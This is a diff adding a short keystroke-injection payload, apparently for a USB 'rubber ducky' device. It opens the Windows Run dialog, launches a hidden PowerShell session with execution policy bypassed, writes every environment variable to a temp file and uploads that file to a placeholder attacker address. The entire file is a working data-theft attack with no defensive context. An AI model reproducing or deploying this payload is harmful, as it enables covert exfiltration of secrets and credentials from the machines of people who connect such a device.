@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Get-ChildItem Env:|Format-List|Out-File
+STRING  $env:TEMP\e.txt -Encoding utf8;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\e.txt')|Out-Null"
+ENTER
